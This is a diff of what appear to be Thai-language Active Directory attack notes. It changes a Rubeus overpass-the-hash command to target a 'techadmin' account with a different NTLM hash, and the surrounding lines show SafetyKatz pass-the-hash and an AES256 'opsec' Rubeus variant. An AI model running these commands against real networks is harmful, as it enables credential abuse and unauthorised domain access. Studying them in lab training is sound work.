@@ -31,7 +31,7 @@ SafetyKatz.exe "sekurlsa::pth /user:administrator /domain:dollarcorp.moneycorp.l
 
 ```powershell
 # แบบที่ 1 — ใช้ NTLM Hash (ไม่ต้องการสิทธิ์ Admin)
-.\Loader.exe -path .\Rubeus.exe -args asktgt /user:FINANCE$ /rc4:837402eafa59aa1cc1155ed08f112df3 /domain:tech.corp /createnetonly:C:\Windows\System32\cmd.exe /show /ptt
+.\Loader.exe -path .\Rubeus.exe -args asktgt /user:techadmin /rc4:89b328bd1f40c088e1ba7646013a867a /domain:tech.corp /createnetonly:C:\Windows\System32\cmd.exe /show /ptt
 
 # แบบที่ 2 — ใช้ AES256 (เงียบกว่า แต่ต้องการสิทธิ์ Admin)
 Rubeus.exe asktgt /user:administrator /aes256:abc123... /opsec /createnetonly:C:\Windows\System32\cmd.exe /show /ptt
